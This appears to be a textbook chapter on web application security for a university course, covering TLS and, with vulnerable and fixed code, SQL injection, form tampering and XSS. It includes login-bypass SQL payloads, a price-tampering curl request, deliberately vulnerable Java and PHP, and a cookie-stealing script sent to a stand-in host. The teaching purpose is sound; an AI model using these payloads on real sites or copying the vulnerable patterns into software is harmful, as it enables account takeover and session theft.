@@ -1,0 +1,269 @@
+---
+title: Web Application Security
+slug: web-application-security
+order: 8
+description: Security policy, SSL/TLS, and application-level threats — SQL injection, form tampering, and cross-site scripting — with vulnerable-vs-fixed code for each so the exam-tested mechanics are never abstract.
+objectives:
+  - Explain what a web application security policy defines and why it matters even before any code is written
+  - Describe the SSL/TLS handshake at a conceptual level and explain what a certificate actually proves
+  - Differentiate network-level security from application-level security
+  - Identify a SQL injection vulnerability in code and rewrite it safely using a parameterized query
+  - Explain why server-side validation is mandatory even when client-side validation already exists
+  - Differentiate stored and reflected cross-site scripting and describe the fix for each
+prerequisites:
+  - Server-Side Programming and Databases (relational data access)
+  - JSP, Servlet, PHP, and JDBC (PreparedStatement)
+tags: [security, security-policy, ssl, tls, https, network-level-security, application-level-security, sql-injection, prepared-statement, form-tampering, server-side-validation, xss, cross-site-scripting, owasp]
+sources:
+  - type: ai-generated
+    citation: Compiled from standard web-security references (OWASP conventions) following the NU syllabus outline
+  - type: official-syllabus
+    citation: NU MCSE Syllabus 2021–22, Course 610209
+---
+
+Every earlier chapter in this subject built something that works. This chapter is about what happens when it meets someone who wants to break it. Web application security is one of the heaviest-weighted topics on the 610209 syllabus: a working CRUD application and a "production-ready" one are not the same thing, and the gap is almost entirely security — SSL/TLS at the transport layer, and SQL injection, form tampering, and cross-site scripting at the application layer. Each has a concrete, memorizable vulnerable-code-versus-fixed-code pattern, which is exactly how this topic is examined.
+
+## In simple terms
+
+Security on the web happens in two completely different places, and mixing them up is the single most common exam mistake. **Network-level security** (SSL/TLS, HTTPS) protects data *while it travels* between the browser and the server — think of it as an armored courier van: nobody riding along the route can read or tamper with what's inside. **Application-level security** protects the *application itself* from the data it receives — even if the armored van delivers a package safely, the office still has to check that the package isn't a bomb before opening it. SQL injection, form tampering, and XSS are all "bombs inside the package" problems: the connection was perfectly secure, but the application trusted the contents blindly. <Bn>নেটওয়ার্ক-লেভেল সিকিউরিটি (SSL/TLS) ডেটা পরিবহনের সময় সুরক্ষা দেয় — কেউ মাঝপথে দেখতে বা বদলাতে পারে না। অ্যাপ্লিকেশন-লেভেল সিকিউরিটি হলো সার্ভার যে ডেটা পায়, সেটাকে বিশ্বাস না করে যাচাই করা — নিরাপদ পরিবহনের পরও ভেতরের ডেটা ক্ষতিকর হতে পারে।</Bn> Every technique in this chapter falls under one of these two headings, and every application needs both — one without the other is a half-finished lock.
+
+## Web application security policy
+
+Before any line of security code is written, a mature engineering organization writes a **security policy** — a document, not a piece of code — that states, in plain language, what is expected of the system and the people who build and use it. A policy typically covers, at minimum:
+
+- **Acceptable use** — what the system may be used for, and explicitly what it may not (e.g. no sharing of login credentials, no use of the production database for ad-hoc experiments).
+- **Data handling** — which data is sensitive (passwords, payment details, personal information), how it must be stored (never in plaintext for passwords — see the note on hashing below), and who is allowed to access it.
+- **Incident response** — the steps taken *when*, not *if*, something goes wrong: who is notified, how quickly, how the breach is contained, and how affected users are informed.
+
+A policy is not a technical control by itself — a firewall rule enforces something automatically, while a policy is a human agreement that technical controls are built to satisfy. The policy answers "what must be true"; the rest of this chapter answers "how do we make it true."
+
+<Callout variant="note" title="Passwords belong to data handling, not network security">
+Passwords must never be stored in plaintext, and even simple hashing is not enough on its own — a modern password-hashing algorithm (bcrypt, scrypt, or Argon2) with a per-user salt is the accepted baseline. This is easy to mistake for a network-level topic, but it is entirely about how the application stores data it already received safely over HTTPS.
+</Callout>
+
+## Network-level security: SSL and TLS
+
+<Definition term="SSL/TLS">SSL (Secure Sockets Layer) and its modern successor TLS (Transport Layer Security) are cryptographic protocols that secure data in transit between a client and a server. They provide three guarantees: confidentiality (nobody in between can read the data), integrity (nobody in between can silently alter it), and authentication (the client can verify it is really talking to the server it intended to reach). "SSL" is still used informally even though all modern browsers actually negotiate TLS.</Definition>
+
+HTTPS is simply HTTP carried over a TLS connection instead of a bare TCP connection. Before any HTTP request or response is exchanged, the browser and server perform a **handshake** — a short negotiation that establishes a shared secret key neither of them started with, without ever sending that key across the network in the clear.
+
+<Mermaid caption="A simplified TLS handshake — negotiation and certificate verification happen once, then every subsequent message is encrypted with a session key both sides derived independently." chart={`sequenceDiagram
+    participant C as Browser (Client)
+    participant S as Web Server
+    C->>S: ClientHello (TLS versions supported, cipher suites, random number)
+    S->>C: ServerHello + Certificate (server's public key, issued by a trusted CA)
+    Note over C: Browser checks the certificate against its trusted CA list and the site's domain name
+    C->>S: Key exchange (a secret derived so both sides can compute the same session key)
+    Note over C,S: Both sides now hold an identical symmetric session key
+    C->>S: Encrypted HTTP request
+    S->>C: Encrypted HTTP response`} />
+
+What each step achieves:
+
+1. **ClientHello** — the browser announces which TLS versions and cipher suites (encryption algorithms) it supports, plus a random number used later in key generation.
+2. **ServerHello + Certificate** — the server picks a cipher suite and sends its **digital certificate**, containing its public key and signed by a Certificate Authority (CA) the browser already trusts. The certificate is a claim — "I am `example.com`, and a trusted third party vouches for that" — it proves *identity*, not *trustworthiness* of the site's content.
+3. **Key exchange** — the browser and server use asymmetric cryptography (the server's public/private key pair) to agree on a symmetric session key without ever transmitting that key over the network.
+4. **Encrypted communication** — from here on, every HTTP request and response is encrypted with the fast symmetric session key; asymmetric cryptography is used only briefly during the handshake because it is computationally expensive.
+
+This is why the padlock icon matters: it means the page was delivered over a channel where eavesdropping and tampering are computationally infeasible, and the certificate's domain matches the one the browser connected to. It says nothing about whether the *site itself* is trustworthy or free of the application-level bugs covered in the rest of this chapter — a phishing site can hold a perfectly valid certificate for its own deceptive domain. <Bn>প্যাডলক আইকনের অর্থ হলো ডেটা ট্রান্সপোর্টের সময় নিরাপদ ও এনক্রিপ্টেড — এর মানে এই না যে সাইটটি নিজেই বিশ্বাসযোগ্য।</Bn>
+
+## Application-level security
+
+Network-level security answers "can anyone read or alter this data while it travels?" **Application-level security** answers a different question: "does this application handle the input it receives — and the output it produces — safely?" A site can run entirely over HTTPS and still be trivially broken by a single unescaped form field, because TLS only protects the pipe, not what flows through it.
+
+Every vulnerability in the rest of this chapter shares the same root cause: the application trusted data it should have treated as hostile. That data might come from a form field, a URL parameter, a cookie, or an HTTP header — anything from outside the server's own trusted code is, by definition, untrusted input until it has been validated, escaped, or parameterized for where it is about to be used.
+
+## SQL injection
+
+<Definition term="SQL Injection">SQL injection is a vulnerability where an attacker supplies input that is concatenated directly into a SQL query string, causing the database to execute attacker-controlled SQL instead of (or in addition to) the query the developer intended. It is possible whenever user input reaches a query as raw text rather than as a properly separated parameter.</Definition>
+
+### A vulnerable query
+
+Consider a login check written by directly building the SQL string from form input, exactly as it might appear in a servlet backing a login form built in [JSP, Servlet, PHP, and JDBC](/subject/610209/jsp-servlet-php-and-jdbc/):
+
+```java filename="LoginDao-vulnerable.java"
+String username = request.getParameter("username");
+String password = request.getParameter("password");
+
+String query = "SELECT * FROM users WHERE username = '" + username +
+               "' AND password = '" + password + "'";
+
+Statement stmt = connection.createStatement();
+ResultSet rs = stmt.executeQuery(query);
+if (rs.next()) {
+    // treat as a successful login
+}
+```
+
+This code works perfectly for every honest user. The problem is that `username` and `password` are stitched into the query as raw text, so anything the attacker types becomes part of the SQL the database executes — the query string and the data are never actually separated.
+
+### Anatomy of an injection payload
+
+Suppose an attacker types the following into the **username** field, leaving the password field blank or arbitrary:
+
+```text
+admin'--
+```
+
+The concatenated query becomes:
+
+```sql
+SELECT * FROM users WHERE username = 'admin'--' AND password = ''
+```
+
+In most SQL dialects, `--` starts a line comment, so everything from `--` to the end of the line is discarded by the database. The query the database actually executes is:
+
+```sql
+SELECT * FROM users WHERE username = 'admin'
+```
+
+This returns the `admin` row regardless of the password supplied — the attacker is logged in as `admin` without ever knowing the password. A second classic payload, `' OR '1'='1`, achieves the same result differently: it makes the `WHERE` clause always true, so the query returns the whole `users` table and the application logs the attacker in as whichever row it reads first.
+
+### The safe rewrite: parameterized queries
+
+The fix is not "escape the quotes" — attackers find ways around ad-hoc escaping — it is to never let user input become part of the SQL text at all. A `PreparedStatement`, introduced in [Server-Side Programming and Databases](/subject/610209/server-side-programming-and-databases/) and used throughout the JDBC chapter, sends the query structure and the parameter values to the database as two separate things:
+
+```java filename="LoginDao-safe.java"
+String username = request.getParameter("username");
+String password = request.getParameter("password");
+
+String query = "SELECT * FROM users WHERE username = ? AND password = ?";
+
+PreparedStatement stmt = connection.prepareStatement(query);
+stmt.setString(1, username);
+stmt.setString(2, password);
+
+ResultSet rs = stmt.executeQuery();
+if (rs.next()) {
+    // treat as a successful login
+}
+```
+
+<Definition term="PreparedStatement (Security Context)">A PreparedStatement is a precompiled SQL statement with placeholders (`?`) for parameter values. The database driver sends the query structure once and the parameter values separately, so a value like `admin'--` is always treated as a literal string to compare against the username column — never as executable SQL syntax — which eliminates SQL injection at the mechanism level rather than relying on the developer to escape every dangerous character correctly.</Definition>
+
+With the same `admin'--` payload, the parameterized version simply looks for a row where the username column literally equals the eleven-character string `admin'--`, finds none, and the login fails exactly as it should. This is why the syllabus places JDBC and security back to back: `PreparedStatement` is not just a JDBC convenience, it is the primary defense against the most common web vulnerability in the OWASP Top 10, year after year.
+
+## Form modification and tampering
+
+Client-side validation — HTML `required` attributes, JavaScript checks, `maxlength`, restricted dropdown lists — improves user experience with instant feedback, but provides **zero security**, because it runs entirely inside the browser, which the user fully controls. A user can open developer tools and edit a hidden field, or — more simply — skip the browser altogether and send a raw HTTP request with a tool such as `curl`:
+
+```bash
+curl -X POST https://shop.example.com/checkout \
+  -d "productId=42&quantity=1&price=0.01"
+```
+
+If the server trusts the `price` field instead of looking up the real price for `productId=42` in its own database, the attacker has just bought a full-price product for one cent — no browser or form was ever involved. The client-side form was never a security boundary; it was only ever a convenience layer, and `curl` has no obligation to be well-behaved.
+
+<Definition term="Server-Side Validation">Server-side validation is the re-checking of every incoming value on the server, independent of and in addition to any client-side checks, because the server is the only place the application fully controls. This includes re-validating data types, ranges, and business rules, and — critically for the example above — never trusting a price, permission level, or identifier supplied by the client when the server can compute or look up the authoritative value itself.</Definition>
+
+The correct fix for the checkout example is straightforward: the controller looks up the price for `productId=42` from the product table itself and ignores whatever price value the client submitted entirely. More generally, the rule is: **client-side validation is for user experience; server-side validation is for security**, and every field that affects money, permissions, or ownership must be re-derived or re-checked on the server, never taken at face value from the request.
+
+## Cross-site scripting (XSS)
+
+<Definition term="Cross-Site Scripting (XSS)">Cross-site scripting is a vulnerability where an attacker gets malicious script (typically JavaScript) to run in another user's browser, in the security context of the trusted site. It happens when an application takes untrusted input and writes it into an HTML response without properly encoding it, so the browser cannot tell the attacker's script apart from content the site actually intended to send.</Definition>
+
+XSS matters because a script running inside a victim's already-logged-in browser can read cookies, make requests as the victim, or silently exfiltrate anything on screen — it is not a "the page looks wrong" bug, it is a full session-hijacking and data-theft primitive.
+
+### Stored XSS
+
+Suppose a comment box on a product page saves whatever a user types and later echoes it back to every visitor:
+
+```php filename="comment-vulnerable.php"
+// Saving the comment (simplified)
+$comment = $_POST['comment'];
+saveCommentToDatabase($productId, $comment);
+
+// Rendering comments for every visitor
+foreach (getCommentsForProduct($productId) as $c) {
+    echo "<div class='comment'>" . $c . "</div>";
+}
+```
+
+If an attacker submits a comment containing `<script>document.location='https://evil.example/steal?c=' + document.cookie</script>`, that string is saved exactly as-is. Every subsequent visitor who loads the page has that script silently executed — this is **stored XSS**: the payload lives permanently in the application's own data, attacking every future viewer, not just the attacker.
+
+### Reflected XSS
+
+A search page that echoes the search term back into the results page is a classic reflected case:
+
+```php filename="search-vulnerable.php"
+$term = $_GET['q'];
+echo "<p>Search results for: " . $term . "</p>";
+```
+
+Here nothing is stored — the payload lives in the URL itself, e.g. `search.php?q=<script>...</script>`, and the attacker must trick a specific victim into clicking that crafted link. The script only executes for whoever follows the link, which is why this is called **reflected**: the server "reflects" the payload straight back in the same response, with no database involved.
+
+| Aspect | Stored XSS | Reflected XSS |
+|---|---|---|
+| Where the payload lives | Saved in the application's database | In the request URL or form submission only |
+| Who is affected | Every visitor who views the affected page | Only the victim who clicks the crafted link |
+| Attacker effort | One submission, persists indefinitely | Must social-engineer a victim into clicking a link |
+| Typical source | Comments, reviews, profile fields, forum posts | Search boxes, error messages that echo input |
+
+### The fix: output encoding
+
+The vulnerability in both cases is identical: user-controlled text is written into HTML without telling the browser "treat this as plain text, not markup." The fix is **output encoding** (escaping) — converting HTML-special characters (`<`, `>`, `&`, `"`, `'`) into harmless entity equivalents immediately before the value is written into the page:
+
+```php filename="comment-safe.php"
+foreach (getCommentsForProduct($productId) as $c) {
+    echo "<div class='comment'>" . htmlspecialchars($c, ENT_QUOTES, 'UTF-8') . "</div>";
+}
+```
+
+With encoding applied, the stored payload `<script>...</script>` is rendered as the literal, inert text `&lt;script&gt;...&lt;/script&gt;` — visible as text, never executed as code. The same fix applies to the search example: encode `$term` at the point it is written into HTML, not at the point it was read from the request, since a value may legitimately need its raw form for other purposes (e.g. a database lookup) first.
+
+<Callout variant="warning" title="Encode at the point of output, not the point of input">
+A common mistake is to "sanitize" input once on receipt and assume it is safe everywhere. Encode data for the specific context it is about to enter — HTML body, HTML attribute, URL, or JavaScript string each have different rules — as close as possible to where the value is actually written out.
+</Callout>
+
+## Real-life example
+
+A small Bangladeshi online bookstore's review section saved reviewer text straight into the product page's HTML. During a routine security check, a tester submitted `<script>alert(document.cookie)</script>` as a review, and the very next visitor's browser popped up their own session cookie — proof of stored XSS, since the script had been saved and now fired for every visitor. Separately, the same site's login form was found vulnerable to the classic `' OR '1'='1` payload in the username field, because the login query was built with string concatenation. Both were fixed the same week: the query was rewritten with a `PreparedStatement`, and every place user text was rendered into HTML was passed through `htmlspecialchars()` first. The site was already fully on HTTPS throughout — exactly the point of this chapter: network-level security had never been the weak point.
+
+## Key points
+
+<KeyPoints>
+- Network-level security (SSL/TLS/HTTPS) protects data in transit; application-level security protects the application from the data it receives — an application needs both.
+- The TLS handshake: ClientHello → ServerHello + certificate → key exchange → encrypted communication with a shared symmetric session key.
+- A certificate proves identity (this domain, vouched for by a trusted CA) — it does not prove the site's content or intentions are trustworthy.
+- A security policy defines acceptable use, data handling, and incident response at a human/organizational level, before any technical control is written.
+- SQL injection happens when user input is concatenated into SQL text; a `PreparedStatement` with `?` placeholders separates query structure from data and eliminates it structurally.
+- Classic injection payloads: `admin'--` (comments out the rest of the query) and `' OR '1'='1` (makes the WHERE clause always true).
+- Client-side validation is for user experience only — a user can bypass the browser entirely with a tool like `curl`, so every security-relevant check must be repeated on the server.
+- Stored XSS persists in the application's own data and attacks every future viewer; reflected XSS lives only in a single crafted URL and needs a victim to click it.
+- The fix for XSS is output encoding (e.g. `htmlspecialchars()`) applied at the point data is written into HTML, not only when it is first received.
+</KeyPoints>
+
+## Common mistakes
+
+<CommonMistakes>
+- Describing HTTPS/SSL as sufficient security on its own, ignoring that application-level bugs (SQLi, XSS) are completely unaffected by the transport being encrypted.
+- Confusing a security policy (a document defining expectations) with a technical control (code that enforces something automatically).
+- "Fixing" SQL injection by escaping quotes manually instead of switching to a `PreparedStatement` — manual escaping is fragile and easy to bypass.
+- Trusting a price, role, or identifier submitted by the client (hidden form field, query parameter) instead of re-deriving it from the server's own data.
+- Believing client-side JavaScript validation is a security measure — it can always be bypassed by editing the DOM or sending requests directly.
+- Mixing up stored and reflected XSS — stored lives in the database and hits every visitor, reflected lives in a URL and needs a victim to click a specific link.
+- Encoding input only when it is received instead of encoding output at the point it is written into HTML, missing that the same value may need different encoding in different contexts.
+</CommonMistakes>
+
+## Quick revision
+
+<RevisionBox>
+- SSL/TLS handshake: ClientHello → ServerHello + certificate → key exchange → encrypted communication. Certificate proves identity, not trustworthiness.
+- Network-level security = protects data in transit. Application-level security = protects the app from the input/output it handles.
+- Security policy = acceptable use + data handling + incident response, at the organizational level.
+- SQL injection: fix with `PreparedStatement` (`?` placeholders), never string concatenation. Payloads: `admin'--`, `' OR '1'='1`.
+- Client-side validation = UX only. Server-side validation = mandatory security; never trust a client-supplied price/role/ID.
+- XSS: stored = saved in DB, hits everyone; reflected = in the URL, hits whoever clicks the link. Fix = output encoding (`htmlspecialchars()` or equivalent) at the point of display.
+</RevisionBox>
+
+## Exam focus
+
+<ExamTip>
+This is one of the highest-yield topics in the course — expect at least one full broad question naming SQL injection or XSS directly, often asking for a vulnerable code snippet and its fix. Memorize the `PreparedStatement` rewrite pattern exactly (it is the same shape every time: build the query with `?`, then `setString`/`setInt` per parameter) and be ready to explain *why* it works, not just recite it. No official past paper for this subject is available locally yet, so the question below models the pattern to expect rather than a transcribed exam question.
+</ExamTip>
+
+<QuestionCard provenance="practice" marks={10} source="Practice question in the style of NU web-engineering papers">
+A login page builds its query as `"SELECT * FROM users WHERE username='" + user + "' AND password='" + pass + "'"`. (a) Explain what happens if a user enters `admin'--` as the username. (b) Rewrite the code securely using a PreparedStatement. (c) Name and briefly describe one other application-level vulnerability besides SQL injection.
+
+**Answer sketch:** (a) `--` comments out the rest of the query, so the WHERE clause effectively becomes `username='admin'`, logging the attacker in as admin with no password check. (b) Use `connection.prepareStatement("SELECT * FROM users WHERE username = ? AND password = ?")` then `setString(1, user)` and `setString(2, pass)` before `executeQuery()`. (c) Cross-site scripting (XSS) — unescaped user input rendered into HTML lets an attacker run script in another user's browser; fixed with output encoding such as `htmlspecialchars()`.
+</QuestionCard>
